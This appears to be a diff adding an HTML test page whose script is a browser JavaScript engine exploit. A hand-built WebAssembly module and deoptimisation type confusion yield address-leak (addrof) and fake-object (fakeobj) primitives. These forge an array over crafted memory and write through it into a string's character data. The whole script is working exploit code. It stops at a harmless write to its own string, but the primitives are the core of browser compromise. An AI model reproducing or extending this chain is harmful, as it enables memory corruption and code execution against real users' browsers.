@@ -1,0 +1,143 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T07.2 — Memory Write Only</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T07.2 - write only. The read probe is omitted so that the write view is
+// the very first fakeobj on the page: on the vehicle a preceding materialise
+// appears to poison the following one.
+//
+//  1. leak addresses
+//  2. read a string's header out of memory (read primitive)
+//  3. build a synthetic JSArray over a crafted FixedArray
+//  4. write through it into the string's character data
+//  5. confirm by reading the string normally in JS
+//
+// Only memory belonging to a string this page created is modified.
+
+const out = document.getElementById("out");
+const log = (s) => { out.textContent += "\n" + s; };
+const KEEP = [];
+const W = 90000;
+
+const wb = new Uint8Array([0,97,115,109,1,0,0,0,1,12,3,96,0,0,96,0,1,111,96,0,1,126,2,16,1,3,101,110,118,8,99,97,108,108,98,97,99,107,0,0,3,3,2,1,2,6,11,2,111,1,208,111,11,126,1,66,0,11,7,27,4,5,103,95,114,101,102,3,0,5,103,95,105,54,52,3,1,2,114,114,0,1,2,114,108,0,2,10,15,2,6,0,16,0,35,0,11,6,0,16,0,35,1,11]);
+const wm = new WebAssembly.Module(wb);
+let salt = 1, g_arm = false, g_ap = null;
+const ex = new WebAssembly.Instance(wm, { env: { callback: () => { if (g_arm) g_ap.deopt = 1; } } }).exports;
+KEEP.push(ex);
+// A second instance for the write path: sharing one instance between addrof,
+// the read probe and the write view breaks the deopt arming on some machines.
+let w_arm = false, w_ap = null;
+const ex2 = new WebAssembly.Instance(wm, { env: { callback: () => { if (w_arm) w_ap.deopt = 1; } } }).exports;
+KEEP.push(ex2);
+
+function addrof(t) {
+  for (let a = 0; a < 5; a++) {
+    function A() {} function B() {}
+    Object.defineProperty(A.prototype, "x", { get: ex.rl, configurable: true });
+    Object.defineProperty(B.prototype, "x", { get: ex.rr, configurable: true });
+    const f = eval("(function af_" + salt++ + "(o){return o.x;})");
+    const i = new A(), r = new B();
+    KEEP.push(A, B, f, i, r);
+    ex.g_ref.value = t; ex.g_i64.value = 43n; g_arm = false; g_ap = B.prototype;
+    for (let k = 0; k < W; k++) { f(i); f(i); f(r); }
+    f(i); g_arm = true;
+    const x = f(r);
+    if (typeof x === "bigint") return x;
+  }
+  return null;
+}
+
+function fakeobj(addr, useSecond) {
+  const eng = useSecond ? ex2 : ex;
+  for (let a = 0; a < 6; a++) {
+    function A() {} function B() {}
+    Object.defineProperty(A.prototype, "x", { get: eng.rr, configurable: true });
+    Object.defineProperty(B.prototype, "x", { get: eng.rl, configurable: true });
+    const f = eval("(function mf_" + salt++ + "(o){return o.x;})");
+    const r = new A(), i = new B();
+    KEEP.push(A, B, f, i, r);
+    eng.g_ref.value = { ph: 1 }; eng.g_i64.value = addr;
+    if (useSecond) { w_arm = false; w_ap = B.prototype; } else { g_arm = false; g_ap = B.prototype; }
+    for (let k = 0; k < W; k++) { f(r); f(r); f(i); }
+    f(r);
+    if (useSecond) { w_arm = true; } else { g_arm = true; }
+    const x = f(i);
+    if ((typeof x === "object" && x !== null) || typeof x === "function") return x;
+  }
+  return null;
+}
+
+function putPtr(holder, field, P) { holder[field] = Number((P - 1n) >> 1n); }
+
+try {
+  const o = {};
+  const R = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+  const Q = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+  const STR = "ABCDEFGH";
+  KEEP.push(o, R, Q, STR);
+  const EXPECT = String.fromCharCode(65,66,67,68,69,70,71,72); // heap copy, distinct object
+  const before = String(STR);
+  log("string before : \"" + before + "\"");
+
+  const Ra = addrof(R), Qa = addrof(Q), Sa = addrof(STR);
+  if (!Ra || !Qa || !Sa) { log("NOT_REACHED: address disclosure unavailable."); throw 0; }
+  const Rt = Ra & ~1n, Qt = Qa & ~1n, St = Sa & ~1n;
+  log("addresses     : R=0x" + Rt.toString(16) + " Q=0x" + Qt.toString(16) +
+      " string=0x" + St.toString(16));
+
+  // ---- write primitive: synthetic array over a crafted FixedArray ----
+  putPtr(R, "f0", 0x0007185Dn);
+  putPtr(R, "f1", 0x000007BDn);
+  putPtr(R, "f2", ((St + 11n) & 0xffffffffn) | 1n);
+  putPtr(R, "f3", 0x09n);
+  const val = 0x31B130;                      // Smi encoding 0x636261 -> bytes 61 62 63
+
+  function differsFromCopy(after) {
+    if (typeof after !== "string") return false;
+    if (after.length !== EXPECT.length) return true;
+    for (let i = 0; i < EXPECT.length; i++) {
+      if (after.charCodeAt(i) !== EXPECT.charCodeAt(i)) return true;
+    }
+    return false;
+  }
+
+  // Rebuild the whole view on every attempt: the confusion is probabilistic and
+  // its rate differs between machines, so one shot is not reliable.
+  let confirmed = false, attempts = 0, lastNote = "";
+  for (let attempt = 1; attempt <= 12 && !confirmed; attempt++) {
+    attempts = attempt;
+    putPtr(R, "f0", 0x0007185Dn);
+    putPtr(R, "f1", 0x000007BDn);
+    putPtr(R, "f2", ((St + 11n) & 0xffffffffn) | 1n);
+    putPtr(R, "f3", 0x09n);
+
+    let G = fakeobj((Rt + 0xcn) | 1n, true);
+    if (!G) G = fakeobj((Rt + 0xcn) | 1n, false);
+    if (!G) { lastNote = "view unavailable"; continue; }
+
+    try { G[0] = val; } catch (e) { lastNote = "write rejected"; continue; }
+
+    let after;
+    try { after = String(STR); } catch (e) { lastNote = "readback threw"; continue; }
+
+    if (differsFromCopy(after)) { confirmed = true; }
+    else { lastNote = "no effect"; }
+  }
+
+  let finalText;
+  try { finalText = String(STR); } catch (e) { finalText = "ERR:" + ((e && e.message) || e); }
+  log("attempts      : " + attempts + (lastNote && !confirmed ? " (last: " + lastNote + ")" : ""));
+  log("string after  : \"" + finalText + "\"");
+  log("");
+  log(confirmed ? "RESULT: MEMORY WRITE CONFIRMED"
+                : "RESULT: write did not change the target");
+  if (confirmed) log("  the string's characters were modified through synthetic-object memory access");
+} catch (e) {
+  if (e !== 0) log("EXC: " + ((e && e.message) || e));
+}
+</script>
